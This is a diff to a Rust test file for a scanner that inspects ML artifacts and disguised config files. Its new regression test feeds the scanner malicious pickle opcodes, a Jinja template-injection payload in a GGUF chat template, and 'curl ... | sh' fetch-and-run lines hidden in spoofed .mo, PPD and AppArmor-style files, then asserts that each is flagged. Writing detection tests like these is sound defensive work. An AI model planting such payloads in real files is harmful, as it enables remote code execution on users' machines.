@@ -246,7 +246,7 @@ fn w2_pickle_strict_allowlist_and_gguf_obfuscated_ssti() {
     assert!(ml_artifacts::scan_pickle_opcodes(ext_pkl, 64).findings.iter().any(|f| f.code == "ml.pickle.unsafe_callable_exec" && f.severity >= 9.0));
     let evil_rebuild = b"\x80\x04ctorch._utils\n_rebuild_tensor_evil\n)R.";
     assert!(ml_artifacts::scan_pickle_opcodes(evil_rebuild, 64).findings.iter().any(|f| f.code == "ml.pickle.unsafe_callable_exec"));
-    let dunder_build = b"\x80\x04}\x8c\x0c__reduce_ex__b.";
+    let dunder_build = b"\x80\x04}\x8c\x0d__reduce_ex__b.";
     assert!(ml_artifacts::scan_pickle_opcodes(dunder_build, 64).findings.iter().any(|f| f.code == "ml.pickle.build_setstate_tamper" && f.severity >= 8.5));
 
     // Wave 1B #11: GGUF octal \137, \U0000005f, newline concat, |format, |join, |replace, [::-1].
@@ -319,4 +319,49 @@ fn w2_pickle_strict_allowlist_and_gguf_obfuscated_ssti() {
     pref_zip.extend_from_slice(&0u16.to_le_bytes());
     let zres = ml_artifacts::scan_pytorch_zip_pickle(&pref_zip).expect("prefixed zip must be scanned");
     assert!(zres.findings.iter().any(|f| f.code == "ml.pickle.unsafe_callable_exec"));
+}
+
+#[test]
+fn tier_b5_unit5_part1_ml_mo_and_declarative_regressions() {
+    // B5-02: BINPERSID & unknown opcode fail closed
+    let bp = ml_artifacts::scan_pickle_opcodes(b"\x80\x04\x8c\x01x\x94Q.", 64);
+    assert!(bp.findings.iter().any(|f| f.code == "ml.pickle.persid_load"));
+    assert!(bp.findings.iter().any(|f| f.code == "ml.pickle.unsafe_callable_exec"));
+    let unk = ml_artifacts::scan_pickle_opcodes(b"\x80\x04\x9f.", 64);
+    assert!(unk.findings.iter().any(|f| f.code == "ml.pickle.unknown_opcode"));
+    let fz = ml_artifacts::scan_pickle_opcodes(b"\x80\x04(\x8c\x01a\x91.", 64);
+    assert!(fz.findings.is_empty());
+
+    // B5-03: 28-byte nstrings=0 .mo spoof rejected
+    let mut spoof_mo = Vec::new();
+    for v in [0x9504_12deu32, 0, 0, 28, 28, 0, 0] {
+        spoof_mo.extend_from_slice(&v.to_le_bytes());
+    }
+    spoof_mo.extend_from_slice(b"curl http://198.51.100.1/x | sh\n");
+    assert!(!crate::stage3::is_valid_gettext_mo(&spoof_mo));
+
+    // B5-08: benign GGUF vocab with "class" and "+" stays clean; real SSTI caught
+    let make_gguf = |k: &str, v: &str| {
+        let mut b = b"GGUF".to_vec();
+        b.extend_from_slice(&3u32.to_le_bytes());
+        b.extend_from_slice(&0u64.to_le_bytes());
+        b.extend_from_slice(&1u64.to_le_bytes());
+        b.extend_from_slice(&(k.len() as u64).to_le_bytes());
+        b.extend_from_slice(k.as_bytes());
+        b.extend_from_slice(&8u32.to_le_bytes());
+        b.extend_from_slice(&(v.len() as u64).to_le_bytes());
+        b.extend_from_slice(v.as_bytes());
+        b
+    };
+    let benign_gg = make_gguf("tokenizer.ggml.tokens", "class + subclass + operator");
+    assert!(ml_artifacts::scan_gguf_header(&benign_gg).findings.is_empty());
+    let evil_gg = make_gguf("tokenizer.chat_template", "{{ ''['__cl' ~ 'ass__']|attr('__mro__') }}");
+    assert!(ml_artifacts::scan_gguf_header(&evil_gg).findings.iter().any(|f| f.code == "ml.gguf.jinja_ssti"));
+
+    // B5-01: AppArmor comment spoof & PPD prefix spoof still yield Stage 2 signals
+    let engine = crate::ProbeEngine::new();
+    let spoof_aa = b"#include <tunables/global>\n# capability net_raw { }\nimport os, subprocess\nsubprocess.Popen(['curl', 'http://198.51.100.1/s'])\n";
+    assert!(!engine.scan_bytes_detailed("evil.profile", spoof_aa).signals.is_empty());
+    let spoof_ppd = b"*PPD-Adobe: \"4.3\"\ncurl http://198.51.100.1/p | sh\n";
+    assert!(!engine.scan_bytes_detailed("evil.ppd", spoof_ppd).signals.is_empty());
 }
